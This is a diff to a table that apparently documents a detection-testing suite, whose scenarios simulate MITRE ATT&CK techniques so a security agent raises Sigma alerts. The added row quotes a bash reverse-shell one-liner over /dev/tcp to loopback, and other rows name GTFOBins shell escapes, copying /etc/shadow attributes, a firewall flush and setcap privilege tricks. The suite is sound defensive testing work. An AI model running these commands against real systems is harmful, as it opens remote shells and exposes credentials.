@@ -68,6 +68,7 @@ Unless noted, a scenario runs as an ordinary user against an agent started with
 | `touch-timestomp-service.sh` | `touch -r` onto a throwaway `*.service` file in a work directory | `T1070.006` (two alerts: Sigma, the new file times) | `bpf` in the active LSM list |
 | `firewall-flush.sh` | `iptables -F` inside a throwaway network namespace; the host's rules are untouched | `T1562.004` (Sigma) | opt-in: root, `iptables` (not on every box), `unshare` |
 | `shell-pipe-to-shell.sh` | A harmless `bash -c` one-liner piped into `sh` | `T1059.004` (Sigma) | |
+| `reverse-shell.sh` | The textbook `bash -i >& /dev/tcp/127.0.0.1/PORT 0>&1` reverse shell, answering `id` and `exit` for a loopback listener on the same host | `T1059.004/T1071` (Sigma, two alerts: `setsid` and the bash it starts), `T1571` (the listener) | `nc`, `setsid` |
 | `gtfobins-shells.sh` | The shell escape of apt (rpm on an RPM-family host), awk, capsh, env, find, flock, gcc, nice, rsync, ssh and vim, each shell doing nothing | `T1059.004` ×12, `T1059.004/T1548` ×2 (Sigma) | `capsh`, `dash`, `gcc`, `rsync`, `ssh`, `vim`, `apt-get` or `rpm` |
 | `shadow-file-copy.sh` | `cp --attributes-only /etc/shadow` into a work directory: the copy takes the mode and owner and none of the data | `T1003.008` (Sigma, and the credential-read rule on the open) | root |
 | `setcap-shell-uid.sh` | `setcap cap_setuid+ep` on a copy of `/bin/true` named `bash`, in a work directory | `T1548` (Sigma) | opt-in: root, `setcap` (libcap2-bin, not on every box) |
